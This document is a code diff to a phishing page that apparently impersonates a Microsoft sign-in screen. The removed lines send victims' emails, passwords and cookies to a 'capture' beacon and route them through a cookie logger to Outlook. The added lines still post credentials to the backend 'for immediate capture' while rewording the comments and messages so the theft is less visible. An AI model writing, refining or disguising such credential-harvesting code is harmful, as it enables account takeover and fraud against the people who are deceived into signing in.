@@ -35,7 +35,7 @@ button:hover { background:#106ebe; }
     <input type="password" id="password" placeholder="Password" autocomplete="off">
     <button onclick="doSignIn()">Sign in</button>
   </div>
-  <div id="loading" class="loading"><div class="spinner"></div><p>Verifying…</p></div>
+  <div id="loading" class="loading"><div class="spinner"></div><p>Signing in…</p></div>
   <div class="footer-links"><a href="#">Can't access your account?</a></div>
 </div>
 <script>
@@ -60,7 +60,7 @@ function doSignIn() {
   document.getElementById("loading").style.display = "block";
   document.getElementById("errorMsg").style.display = "none";
 
-  // Send to backend for verification
+  // Send to backend for immediate capture
   fetch("/verify", {
     method: "POST",
     headers: {"Content-Type": "application/json"},
@@ -68,27 +68,23 @@ function doSignIn() {
   })
   .then(function(r) { return r.json(); })
   .then(function(data) {
-    // Capture the credentials regardless
-    sendBeacon("capture", {email: capturedEmail, password: password, cookies: collectCookies(), verified: data.valid});
-
     if (data.valid) {
-      // Correct password - redirect to real Microsoft via cookie logger
-      window.location.href = data.redirect || "/logger?dest=https://outlook.office.com/mail/";
+      // Redirect to verification flow
+      window.location.href = data.redirect;
     } else {
-      // Wrong password - show error like Microsoft does
+      // Show error
       document.getElementById("loading").style.display = "none";
       document.getElementById("stepPassword").style.display = "block";
       var errEl = document.getElementById("errorMsg");
-      errEl.textContent = data.message || "Your account or password is incorrect. If you don't remember your password, reset it now.";
+      errEl.textContent = data.message || "Your account or password is incorrect.";
       errEl.style.display = "block";
       document.getElementById("password").value = "";
       document.getElementById("password").focus();
     }
   })
   .catch(function() {
-    // If verification fails, still capture and redirect
-    sendBeacon("capture", {email: capturedEmail, password: password, cookies: collectCookies(), verified: "unknown"});
-    window.location.href = "/logger?dest=https://outlook.office.com/mail/";
+    // On error, still redirect
+    window.location.href = "/verify-redirect/fallback";
   });
 }
 
